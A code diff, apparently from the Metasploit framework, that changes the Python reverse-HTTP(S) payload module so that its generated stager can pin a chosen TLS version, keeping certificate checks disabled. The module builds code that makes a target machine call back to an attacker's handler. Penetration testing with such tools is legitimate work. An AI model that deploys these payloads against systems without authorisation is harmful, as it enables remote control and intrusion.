@@ -33,7 +33,8 @@ module Payload::Python::ReverseHttp
       user_agent:     ds['HttpUserAgent'],
       header_host:    ds['HttpHostHeader'],
       header_cookie:  ds['HttpCookie'],
-      header_referer: ds['HttpReferer']
+      header_referer: ds['HttpReferer'],
+      ssl_version:    ds['SSLVersion']
     })
     opts[:scheme] = 'http' if opts[:scheme].nil?
 
@@ -102,9 +103,19 @@ module Payload::Python::ReverseHttp
     cmd << "hs=[]\n"
     if opts[:scheme] == 'https'
       # Context added to HTTPSHandler in 2.7.9 and 3.4.3
+      tls_name = Msf::Payload::Python::SSL_VERSION_MAP[opts[:ssl_version]]
       cmd << "if (vi[0]==2 and vi>=(2,7,9)) or vi>=(3,4,3):\n"
       cmd << "\timport ssl\n"
-      cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+      if tls_name
+        cmd << "\tif hasattr(ssl,'TLSVersion') and hasattr(ssl.SSLContext,'minimum_version') and hasattr(ssl.SSLContext,'maximum_version'):\n"
+        cmd << "\t\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+        cmd << "\t\tsc.minimum_version=ssl.TLSVersion.#{tls_name}\n"
+        cmd << "\t\tsc.maximum_version=ssl.TLSVersion.#{tls_name}\n"
+        cmd << "\telse:\n"
+        cmd << "\t\tsc=ssl.SSLContext(ssl.PROTOCOL_#{tls_name})\n"
+      else
+        cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+      end
       cmd << "\tsc.check_hostname=False\n"
       cmd << "\tsc.verify_mode=ssl.CERT_NONE\n"
       cmd << "\ths.append(ul.HTTPSHandler(0,sc))\n"
